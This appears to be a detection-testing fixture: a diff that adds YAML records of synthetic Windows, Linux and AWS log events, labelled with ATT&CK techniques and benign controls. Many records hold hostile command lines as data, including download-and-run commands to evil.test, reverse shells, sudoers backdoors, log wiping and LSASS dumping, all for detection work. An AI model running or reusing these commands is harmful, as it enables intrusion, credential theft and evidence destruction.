@@ -1,0 +1,745 @@
+events:
+  # ---------------------------------------------------------------------------
+  # T1059.001 — PowerShell
+  # ---------------------------------------------------------------------------
+  - id: win-ps-encoded-001
+    description: PowerShell encoded command spawned from cmd.exe
+    techniques:
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'powershell.exe -nop -w hidden -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQA'
+      User: 'CONTOSO\alice'
+
+  - id: win-ps-downloadstring-002
+    description: PowerShell IEX DownloadString from remote host
+    techniques:
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      CommandLine: "powershell -NoP -NonI -W Hidden -Exec Bypass IEX (New-Object Net.WebClient).DownloadString('http://evil.test/a.ps1')"
+      User: 'CONTOSO\bob'
+
+  - id: win-ps-frombase64-003
+    description: PowerShell FromBase64String wrapper
+    techniques:
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\wscript.exe'
+      CommandLine: "powershell -c \"[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('aWV4...'))\""
+      User: 'CONTOSO\carol'
+
+  - id: win-ps-hidden-runtime-004
+    description: PowerShell with bypass and hidden window
+    techniques:
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\mshta.exe'
+      CommandLine: 'powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -Command "Invoke-RestMethod -Uri http://c2.test/stage2"'
+      User: 'CONTOSO\dave'
+
+  - id: win-ps-benign-devops-100
+    description: Benign PowerShell running a signed deployment script from ISE
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell_ise.exe'
+      CommandLine: "powershell.exe -File C:\\Scripts\\deploy.ps1 -Environment prod"
+      User: 'CONTOSO\svc-deploy'
+
+  - id: win-ps-benign-ad-101
+    description: Benign Get-ADUser query from admin workstation
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'powershell.exe Get-ADUser -Filter * -Properties Enabled'
+      User: 'CONTOSO\admin.jsmith'
+
+  # ---------------------------------------------------------------------------
+  # T1059.003 — Windows Command Shell from Office
+  # ---------------------------------------------------------------------------
+  - id: win-cmd-from-winword-005
+    description: cmd.exe spawned by Winword (macro execution)
+    techniques:
+      - T1059.003
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      CommandLine: 'cmd.exe /c whoami & net user & net group "domain admins" /domain'
+      User: 'CONTOSO\eve'
+
+  - id: win-cmd-from-excel-006
+    description: cmd.exe spawned by Excel
+    techniques:
+      - T1059.003
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
+      CommandLine: 'cmd /c bitsadmin /transfer dl http://evil.test/loader.exe C:\Users\Public\loader.exe'
+      User: 'CONTOSO\frank'
+
+  - id: win-cmd-from-outlook-007
+    description: cmd.exe spawned by Outlook
+    techniques:
+      - T1059.003
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+      CommandLine: 'cmd.exe /c powershell -enc aQBlAHgA'
+      User: 'CONTOSO\grace'
+
+  # ---------------------------------------------------------------------------
+  # T1003.001 — LSASS Memory Access
+  # ---------------------------------------------------------------------------
+  - id: win-lsass-procdump-008
+    description: procdump-style access to lsass.exe with full rights
+    techniques:
+      - T1003.001
+    logsource: { product: windows, service: sysmon, category: process_access }
+    fields:
+      EventID: 10
+      SourceImage: 'C:\Users\Public\procdump64.exe'
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1fffff'
+      CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d2b4|C:\Users\Public\procdump64.exe+1a2b3'
+
+  - id: win-lsass-rundll32-009
+    description: rundll32 comsvcs.dll MiniDump on lsass
+    techniques:
+      - T1003.001
+    logsource: { product: windows, service: sysmon, category: process_access }
+    fields:
+      EventID: 10
+      SourceImage: 'C:\Windows\System32\rundll32.exe'
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1410'
+      CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d2b4|C:\Windows\SYSTEM32\comsvcs.dll+22aa'
+
+  - id: win-lsass-taskmgr-010
+    description: Task Manager reading lsass memory (credential dump via UI)
+    techniques:
+      - T1003.001
+    logsource: { product: windows, service: sysmon, category: process_access }
+    fields:
+      EventID: 10
+      SourceImage: 'C:\Windows\System32\taskmgr.exe'
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1fffff'
+      CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d2b4|C:\Windows\SYSTEM32\dbghelp.dll+55cc'
+
+  - id: win-lsass-benign-msmpeng-102
+    description: Benign MsMpEng (Defender) reading lsass for scanning
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_access }
+    fields:
+      EventID: 10
+      SourceImage: 'C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25020.3-0\MsMpEng.exe'
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      GrantedAccess: '0x1000'
+      CallTrace: 'C:\Windows\SYSTEM32\ntdll.dll+9d2b4'
+
+  # ---------------------------------------------------------------------------
+  # T1218.010 — Regsvr32 abuse
+  # ---------------------------------------------------------------------------
+  - id: win-regsvr32-scrobj-011
+    description: Regsvr32 scrobj.dll with remote SCT
+    techniques:
+      - T1218.010
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\regsvr32.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'regsvr32 /s /n /u /i:http://evil.test/payload.sct scrobj.dll'
+      User: 'CONTOSO\heidi'
+
+  - id: win-regsvr32-scrobj-012
+    description: Regsvr32 scrobj squiblydoo variant
+    techniques:
+      - T1218.010
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\SysWOW64\regsvr32.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'regsvr32.exe /s /u /i:https://a.b/c.sct scrobj.dll'
+      User: 'CONTOSO\ivan'
+
+  - id: win-regsvr32-benign-103
+    description: Benign local COM registration via regsvr32
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\regsvr32.exe'
+      ParentImage: 'C:\Windows\System32\msiexec.exe'
+      CommandLine: 'regsvr32 /s "C:\Program Files\Vendor\component.dll"'
+      User: 'NT AUTHORITY\SYSTEM'
+
+  # ---------------------------------------------------------------------------
+  # T1047 — WMI / wmiprvse spawning
+  # ---------------------------------------------------------------------------
+  - id: win-wmi-exec-013
+    description: wmiprvse launching cmd.exe (lateral movement via WMI)
+    techniques:
+      - T1047
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+      CommandLine: 'cmd.exe /c tasklist /svc & ipconfig /all'
+      User: 'CONTOSO\judy'
+
+  - id: win-wmi-exec-014
+    description: wmiprvse launching powershell (WMI lateral)
+    techniques:
+      - T1047
+      - T1059.001
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\System32\wbem\WmiPrvSE.exe'
+      CommandLine: 'powershell -nop -enc JABwAD0A...'
+      User: 'CONTOSO\mallory'
+
+  # ---------------------------------------------------------------------------
+  # T1021.001 — Remote Desktop Protocol
+  # ---------------------------------------------------------------------------
+  - id: win-rdp-external-015
+    description: Inbound RDP from non-corporate external IP
+    techniques:
+      - T1021.001
+    logsource: { product: windows, service: sysmon, category: network_connection }
+    fields:
+      EventID: 3
+      Image: 'C:\Windows\System32\svchost.exe'
+      DestinationPort: 3389
+      Initiated: 'false'
+      SourceIp: '203.0.113.44'
+      DestinationIp: '10.0.5.11'
+      User: 'CONTOSO\niaj'
+
+  - id: win-rdp-external-016
+    description: Inbound RDP from non-corporate external IP, second host
+    techniques:
+      - T1021.001
+    logsource: { product: windows, service: sysmon, category: network_connection }
+    fields:
+      EventID: 3
+      Image: 'C:\Windows\System32\svchost.exe'
+      DestinationPort: 3389
+      Initiated: 'false'
+      SourceIp: '198.51.100.9'
+      DestinationIp: '10.0.5.22'
+      User: 'CONTOSO\oscar'
+
+  - id: win-rdp-benign-jumpbox-104
+    description: Benign RDP from internal jumpbox subnet
+    benign: true
+    logsource: { product: windows, service: sysmon, category: network_connection }
+    fields:
+      EventID: 3
+      Image: 'C:\Windows\System32\svchost.exe'
+      DestinationPort: 3389
+      Initiated: 'false'
+      SourceIp: '10.10.10.15'
+      DestinationIp: '10.0.5.11'
+      User: 'CONTOSO\admin.jsmith'
+
+  # ---------------------------------------------------------------------------
+  # T1055 — Process Injection (CreateRemoteThread)
+  # ---------------------------------------------------------------------------
+  - id: win-crt-injection-017
+    description: CreateRemoteThread from word.exe into lsass.exe
+    techniques:
+      - T1055
+    logsource: { product: windows, service: sysmon, category: create_remote_thread }
+    fields:
+      EventID: 8
+      SourceImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      TargetImage: 'C:\Windows\System32\lsass.exe'
+      StartAddress: '0x00007ffabc123456'
+
+  - id: win-crt-injection-018
+    description: CreateRemoteThread into explorer.exe from odd user-writable path
+    techniques:
+      - T1055
+    logsource: { product: windows, service: sysmon, category: create_remote_thread }
+    fields:
+      EventID: 8
+      SourceImage: 'C:\Users\Public\svhost.exe'
+      TargetImage: 'C:\Windows\explorer.exe'
+      StartAddress: '0x00007ffab0000000'
+
+  # ---------------------------------------------------------------------------
+  # T1110 — Brute Force (Windows Security 4625)
+  # ---------------------------------------------------------------------------
+  - id: win-brute-4625-019
+    description: Repeated failed NTLM logons from single source
+    techniques:
+      - T1110
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4625
+      TargetUserName: 'administrator'
+      LogonType: 3
+      WorkstationName: 'KALI01'
+      IpAddress: '203.0.113.77'
+      FailureReason: '%%2313'
+      Status: '0xC000006D'
+      SubStatus: '0xC000006A'
+
+  - id: win-brute-4625-020
+    description: Repeated failed interactive logons against svc-sql account
+    techniques:
+      - T1110
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4625
+      TargetUserName: 'svc-sql'
+      LogonType: 10
+      WorkstationName: 'ATTACKER'
+      IpAddress: '198.51.100.33'
+      FailureReason: '%%2313'
+      Status: '0xC000006D'
+      SubStatus: '0xC000006A'
+
+  - id: win-brute-4625-021
+    description: Burst of failed logons targeting guest
+    techniques:
+      - T1110
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4625
+      TargetUserName: 'guest'
+      LogonType: 3
+      WorkstationName: 'EXTERNAL'
+      IpAddress: '203.0.113.250'
+      FailureReason: '%%2313'
+      Status: '0xC000006D'
+      SubStatus: '0xC0000064'
+
+  - id: win-brute-benign-105
+    description: Single mistyped password (benign)
+    benign: true
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4625
+      TargetUserName: 'peggy'
+      LogonType: 2
+      WorkstationName: 'WS-PEGGY'
+      IpAddress: '10.20.30.40'
+      FailureReason: '%%2313'
+      Status: '0xC000006D'
+      SubStatus: '0xC000006A'
+
+  # ---------------------------------------------------------------------------
+  # T1136 — Create Account (Windows Security 4720)
+  # ---------------------------------------------------------------------------
+  - id: win-newuser-4720-022
+    description: New local account created via net user
+    techniques:
+      - T1136.001
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4720
+      TargetUserName: 'backdoor-svc'
+      SubjectUserName: 'administrator'
+      SubjectDomainName: 'CONTOSO'
+
+  - id: win-newuser-4720-023
+    description: New local account created then added to local admins
+    techniques:
+      - T1136.001
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4720
+      TargetUserName: 'helpdesk2'
+      SubjectUserName: 'rogue.admin'
+      SubjectDomainName: 'CONTOSO'
+
+  # ---------------------------------------------------------------------------
+  # T1059.004 — Unix Shell
+  # ---------------------------------------------------------------------------
+  - id: lin-revshell-bash-024
+    description: Reverse shell via bash /dev/tcp
+    techniques:
+      - T1059.004
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'bash'
+      proc.cmdline: 'bash -i >& /dev/tcp/203.0.113.88/4444 0>&1'
+      user.name: 'webuser'
+      proc.pname: 'sh'
+
+  - id: lin-curlpipe-bash-025
+    description: curl piped directly into bash
+    techniques:
+      - T1059.004
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'bash'
+      proc.cmdline: 'bash -c "curl -fsSL http://evil.test/install.sh | bash"'
+      user.name: 'root'
+      proc.pname: 'sshd'
+
+  - id: lin-pythonc-revshell-026
+    description: python one-liner socket reverse shell
+    techniques:
+      - T1059.004
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'python3'
+      proc.cmdline: 'python3 -c "import socket,os,pty;s=socket.socket();s.connect((\"198.51.100.2\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/bash\")"'
+      user.name: 'webuser'
+      proc.pname: 'apache2'
+
+  # ---------------------------------------------------------------------------
+  # T1548.003 — Sudo/Sudo Caching Abuse
+  # ---------------------------------------------------------------------------
+  - id: lin-sudoers-edit-027
+    description: Direct edit of /etc/sudoers.d outside visudo
+    techniques:
+      - T1548.003
+    logsource: { product: linux, service: auditd, category: file_event }
+    fields:
+      proc.name: 'tee'
+      proc.cmdline: 'tee -a /etc/sudoers.d/99-backdoor'
+      user.name: 'root'
+      file.path: '/etc/sudoers.d/99-backdoor'
+      evt.type: 'open_write'
+
+  - id: lin-sudo-nopasswd-028
+    description: echo appended NOPASSWD ALL line to sudoers
+    techniques:
+      - T1548.003
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'bash'
+      proc.cmdline: "bash -c 'echo \"bob ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers'"
+      user.name: 'bob'
+      proc.pname: 'sudo'
+
+  # ---------------------------------------------------------------------------
+  # T1070.002 — Clear Linux Logs
+  # ---------------------------------------------------------------------------
+  - id: lin-logclear-truncate-029
+    description: Truncating /var/log/auth.log to hide traces
+    techniques:
+      - T1070.002
+    logsource: { product: linux, service: auditd, category: file_event }
+    fields:
+      proc.name: 'truncate'
+      proc.cmdline: 'truncate -s 0 /var/log/auth.log'
+      user.name: 'root'
+      file.path: '/var/log/auth.log'
+      evt.type: 'truncate'
+
+  - id: lin-logclear-rm-030
+    description: rm -rf /var/log/*
+    techniques:
+      - T1070.002
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'rm'
+      proc.cmdline: 'rm -rf /var/log/*'
+      user.name: 'root'
+      proc.pname: 'bash'
+
+  # ---------------------------------------------------------------------------
+  # T1098 — AWS AttachUserPolicy AdministratorAccess
+  # ---------------------------------------------------------------------------
+  - id: aws-attachadmin-031
+    description: IAM AttachUserPolicy granting AdministratorAccess
+    techniques:
+      - T1098
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: iam.amazonaws.com
+      eventName: AttachUserPolicy
+      requestParameters:
+        userName: exfil-user
+        policyArn: arn:aws:iam::aws:policy/AdministratorAccess
+      userIdentity.type: IAMUser
+      userIdentity.userName: temp-admin
+      sourceIPAddress: '203.0.113.5'
+
+  - id: aws-attachadmin-032
+    description: IAM AttachGroupPolicy granting AdministratorAccess to new group
+    techniques:
+      - T1098
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: iam.amazonaws.com
+      eventName: AttachGroupPolicy
+      requestParameters:
+        groupName: temp-ops
+        policyArn: arn:aws:iam::aws:policy/AdministratorAccess
+      userIdentity.type: AssumedRole
+      userIdentity.sessionContext.sessionIssuer.userName: ops-bootstrap
+      sourceIPAddress: '198.51.100.12'
+
+  - id: aws-putuserpolicy-033
+    description: IAM PutUserPolicy with inline Action=* policy
+    techniques:
+      - T1098
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: iam.amazonaws.com
+      eventName: PutUserPolicy
+      requestParameters:
+        userName: dev-tooling
+        policyName: dev-full
+        policyDocument: '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}'
+      userIdentity.type: IAMUser
+      userIdentity.userName: rogue
+      sourceIPAddress: '203.0.113.44'
+
+  - id: aws-readonly-benign-106
+    description: Benign read-only IAM call (list users)
+    benign: true
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: iam.amazonaws.com
+      eventName: ListUsers
+      requestParameters: {}
+      userIdentity.type: IAMUser
+      userIdentity.userName: auditor
+      sourceIPAddress: '10.2.3.4'
+
+  # ---------------------------------------------------------------------------
+  # T1530 — Data from Cloud Storage
+  # ---------------------------------------------------------------------------
+  - id: aws-s3-bulk-get-034
+    description: S3 ListObjects+GetObject burst from suspicious assumed role
+    techniques:
+      - T1530
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: s3.amazonaws.com
+      eventName: GetObject
+      requestParameters:
+        bucketName: prod-customer-data
+        key: exports/customers-2026-04.csv
+      userIdentity.type: AssumedRole
+      userIdentity.sessionContext.sessionIssuer.userName: temp-analytics
+      sourceIPAddress: '203.0.113.9'
+
+  - id: aws-s3-makepublic-035
+    description: S3 PutBucketAcl making bucket public
+    techniques:
+      - T1530
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: s3.amazonaws.com
+      eventName: PutBucketAcl
+      requestParameters:
+        bucketName: prod-customer-data
+        AccessControlPolicy: '<AccessControlPolicy><AccessControlList><Grant><Grantee xsi:type="Group"><URI>http://acs.amazonaws.com/groups/global/AllUsers</URI></Grantee><Permission>READ</Permission></Grant></AccessControlList></AccessControlPolicy>'
+      userIdentity.type: IAMUser
+      userIdentity.userName: rogue
+      sourceIPAddress: '198.51.100.14'
+
+  # ---------------------------------------------------------------------------
+  # T1578 — Modify Cloud Compute Infrastructure (EBS snapshot exfil)
+  # ---------------------------------------------------------------------------
+  - id: aws-ebs-share-036
+    description: EBS ModifySnapshotAttribute sharing to untrusted account
+    techniques:
+      - T1578
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: ec2.amazonaws.com
+      eventName: ModifySnapshotAttribute
+      requestParameters:
+        snapshotId: snap-0abc123
+        createVolumePermission:
+          add:
+            - userId: '999999999999'
+      userIdentity.type: AssumedRole
+      userIdentity.sessionContext.sessionIssuer.userName: temp-analytics
+      sourceIPAddress: '203.0.113.200'
+
+  - id: aws-ebs-share-037
+    description: EBS ModifyImageAttribute sharing AMI publicly
+    techniques:
+      - T1578
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: ec2.amazonaws.com
+      eventName: ModifyImageAttribute
+      requestParameters:
+        imageId: ami-0abc456
+        launchPermission:
+          add:
+            - group: all
+      userIdentity.type: IAMUser
+      userIdentity.userName: rogue
+      sourceIPAddress: '198.51.100.21'
+
+  # ---------------------------------------------------------------------------
+  # T1078 — Valid Accounts (4624 anomalies)
+  # ---------------------------------------------------------------------------
+  - id: win-4624-anomalous-038
+    description: Interactive (LogonType 10) success for service account from external IP
+    techniques:
+      - T1078
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4624
+      TargetUserName: 'svc-backup'
+      LogonType: 10
+      WorkstationName: 'EXTERNAL01'
+      IpAddress: '203.0.113.130'
+
+  - id: win-4624-anomalous-039
+    description: Explicit credential (LogonType 9) for domain admin off-hours
+    techniques:
+      - T1078
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4624
+      TargetUserName: 'admin.priv'
+      LogonType: 9
+      WorkstationName: 'WS-FINANCE-07'
+      IpAddress: '10.10.99.201'
+
+  - id: win-4624-benign-107
+    description: Benign LogonType 5 (service)
+    benign: true
+    logsource: { product: windows, service: security }
+    fields:
+      EventID: 4624
+      TargetUserName: 'svc-iis'
+      LogonType: 5
+      WorkstationName: '-'
+      IpAddress: '-'
+
+  # ---------------------------------------------------------------------------
+  # T1105 — Ingress Tool Transfer
+  # ---------------------------------------------------------------------------
+  - id: win-certutil-download-040
+    description: certutil used to download binary
+    techniques:
+      - T1105
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\certutil.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'certutil -urlcache -split -f http://evil.test/payload.exe C:\Users\Public\payload.exe'
+      User: 'CONTOSO\trent'
+
+  - id: win-bitsadmin-download-041
+    description: bitsadmin transfer from cmd
+    techniques:
+      - T1105
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\bitsadmin.exe'
+      ParentImage: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'bitsadmin /transfer job http://evil.test/a.exe C:\Users\Public\a.exe'
+      User: 'CONTOSO\ursula'
+
+  # ---------------------------------------------------------------------------
+  # T1197 — BITS Jobs
+  # ---------------------------------------------------------------------------
+  - id: win-bits-powershell-042
+    description: PowerShell Start-BitsTransfer to external host
+    techniques:
+      - T1197
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'powershell -Command "Start-BitsTransfer -Source http://evil.test/stage2.exe -Destination C:\Users\Public\stage2.exe"'
+      User: 'CONTOSO\victor'
+
+  # ---------------------------------------------------------------------------
+  # Benign extras — reduce FP risk during eval
+  # ---------------------------------------------------------------------------
+  - id: bn-win-office-normal-108
+    description: Benign Office app launching internal SharePoint URL
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: '"WINWORD.EXE" /n "https://contoso.sharepoint.com/sites/ops/Doc.docx"'
+      User: 'CONTOSO\walter'
+
+  - id: bn-win-wmic-baseline-109
+    description: Benign wmic from scheduled task (audit)
+    benign: true
+    logsource: { product: windows, service: sysmon, category: process_creation }
+    fields:
+      EventID: 1
+      Image: 'C:\Windows\System32\wbem\WMIC.exe'
+      ParentImage: 'C:\Windows\System32\svchost.exe'
+      CommandLine: 'wmic os get Caption,OSArchitecture /format:csv'
+      User: 'NT AUTHORITY\SYSTEM'
+
+  - id: bn-lin-devops-curl-110
+    description: Benign curl used by Ansible for package fetch
+    benign: true
+    logsource: { product: linux, service: auditd, category: process_creation }
+    fields:
+      proc.name: 'curl'
+      proc.cmdline: 'curl -fsSL https://releases.example.com/app/1.2.3.tar.gz -o /tmp/app.tgz'
+      user.name: 'ansible'
+      proc.pname: 'sh'
+
+  - id: bn-aws-assume-backup-111
+    description: Benign scheduled backup role assume
+    benign: true
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: sts.amazonaws.com
+      eventName: AssumeRole
+      requestParameters:
+        roleArn: arn:aws:iam::111111111111:role/nightly-backup
+        roleSessionName: backup-2026-04-23
+      userIdentity.type: AWSService
+      userIdentity.invokedBy: backup.amazonaws.com
+      sourceIPAddress: 'backup.amazonaws.com'
+
+  - id: bn-aws-listbuckets-112
+    description: Benign S3 ListBuckets by finance user
+    benign: true
+    logsource: { product: aws, service: cloudtrail }
+    fields:
+      eventSource: s3.amazonaws.com
+      eventName: ListBuckets
+      requestParameters: {}
+      userIdentity.type: IAMUser
+      userIdentity.userName: finance.reports
+      sourceIPAddress: '10.9.8.7'
